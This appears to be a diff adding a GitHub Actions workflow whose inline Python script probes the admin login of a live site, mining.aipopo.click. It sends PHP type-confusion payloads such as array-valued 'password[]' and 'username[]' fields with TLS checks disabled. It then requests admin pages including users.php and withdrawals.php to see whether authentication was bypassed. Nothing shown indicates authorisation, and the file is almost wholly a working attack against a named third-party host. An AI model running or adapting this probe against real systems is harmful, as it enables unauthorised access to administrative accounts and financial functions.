@@ -1,0 +1,29 @@
+name: miningtype
+on: workflow_dispatch
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 4
+    steps:
+      - name: mining admin type confusion and post-error session state
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3
+          urllib3.disable_warnings(); B='https://mining.aipopo.click'; H={'User-Agent':'Mozilla/5.0'}
+          cases=[
+            ('pw-array',[('username','admin'),('password[]','x')]),
+            ('pw-keyed',[('username','admin'),('password[x]','x')]),
+            ('user-array',[('username[]','admin'),('password','x')]),
+            ('both-array',[('username[]','admin'),('password[]','x')]),
+            ('pw-true',[('username','admin'),('password','1')]),
+          ]
+          for name,pairs in cases:
+            s=requests.Session(); s.headers.update(H); s.verify=False
+            g=s.get(B+'/admin/login.php',timeout=12,allow_redirects=False)
+            print('CASE',name,'pre',g.status_code,s.cookies.get_dict(),flush=True)
+            r=s.post(B+'/admin/login.php',data=pairs,timeout=12,allow_redirects=False)
+            print('POST',name,r.status_code,len(r.content),r.headers.get('location'),s.cookies.get_dict(),repr(r.text[:1600]),flush=True)
+            for p in ['/admin/','/admin/index.php','/admin/users.php','/admin/withdrawals.php']:
+              q=s.get(B+p,timeout=12,allow_redirects=False)
+              print('POSTGET',name,p,q.status_code,len(q.content),q.headers.get('location'),repr(q.text[:600]),flush=True)
+          PY
